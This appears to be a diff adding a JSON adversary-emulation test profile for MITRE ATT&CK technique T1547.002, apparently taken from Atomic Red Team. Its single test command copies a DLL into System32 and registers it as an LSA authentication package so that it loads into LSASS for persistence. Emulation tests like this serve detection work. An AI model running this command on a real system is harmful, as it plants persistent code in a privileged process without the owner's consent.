@@ -1,0 +1,23 @@
+{
+  "profile_id": "profile_t1547_002",
+  "name": "T1547.002: Authentication Package",
+  "tactical_phase": "Persistence",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1547.002.",
+  "technique_ids": [
+    "T1547.002"
+  ],
+  "chain_sequence": [
+    1
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1547.002",
+      "technique_name": "Authentication Package",
+      "name": "Authentication Package",
+      "auto_generated_guid": "be2590e8-4ac3-47ac-b4b5-945820f2fbe9",
+      "executor": "powershell",
+      "command": "Copy-Item \"$PathToAtomicsFolder\\T1547.002\\bin\\package.dll\" C:\\Windows\\System32\\\nreg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"Authentication Packages\" /t REG_MULTI_SZ /d \"msv1_0\\0package.dll\" /f\n"
+    }
+  ]
+}
